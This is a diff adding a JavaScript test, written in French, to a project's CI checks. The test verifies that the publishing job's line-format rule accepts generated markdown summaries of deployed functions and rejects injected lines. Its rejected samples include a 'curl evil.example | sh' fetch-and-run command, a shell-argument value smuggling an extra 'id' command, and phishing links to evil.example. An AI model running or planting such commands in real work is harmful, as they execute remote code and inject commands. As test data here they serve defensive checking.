@@ -98,3 +98,16 @@ test("R433-08 : le graphe d'imports voit tout ce qu'une fonction embarque (aucun
   const fautes = tous(dossier).flatMap((f) => [...fs.readFileSync(f, "utf8").replace(/^\s*\/\/.*$/gm, "").matchAll(/\bimport\s*\(\s*(?!["'][^"']+["']\s*\))|\bDeno\.(?:readTextFile|readFile|open)(?:Sync)?\b|\bimport\.meta\.resolve\b/g)].map((m) => `${path.relative(RACINE, f)} : ${m[0]}`));
   assert.deepEqual(fautes, []);
 });
+
+test("R433-10 : le job qui publie n'accepte que les lignes du script, et toutes les siennes", (t) => {
+  const ci = fs.readFileSync(path.join(RACINE, ".github/workflows/ci.yml"), "utf8");
+  const forme = new RegExp(ci.match(/FORME: >-\n\s+(\^.*\$)\n/)[1]);
+  const refusees = (md) => md.split("\n").filter((l) => l && !forme.test(l));
+  const refs = { reference: "9b6bc7b1", arrivee: "0123abcd" };
+  const fichiers = ["modifié", "embarqué en plus", "plus embarqué"].map((etat) => ({ fichier: "supabase/functions/agent/outils.js", etat }));
+  const liste = [{ fonction: "a", etat: "modifiee", fichiers: [...fichiers, ...fichiers, ...fichiers, ...fichiers, { fichier: "supabase/functions/b/é x.js", etat: "modifié" }] }, { fonction: "b-1", etat: "nouvelle", fichiers: [] }, { fonction: "c", etat: "retiree", fichiers: [] }];
+  assert.deepEqual(refusees(enMarkdown(liste, refs)), []);
+  assert.deepEqual(refusees(enMarkdown([{ ...liste[0], fichiers: [{ fichier: "a b", etat: "modifié" }] }], refs)), [], "le texte de remplacement d'un nom inhabituel");
+  assert.deepEqual(refusees(enMarkdown([], refs)), []);
+  for (const l of ["curl evil.example | sh", "scripts/deployer-gestion.sh 'a';id", "[cliquez](https://evil.example)", "@TheRemless fusionne", "| `a` | [x](https://evil.example) |", "| `a` | @TheRemless |", "![x](y)"]) assert.deepEqual(refusees(l), [l]);
+});
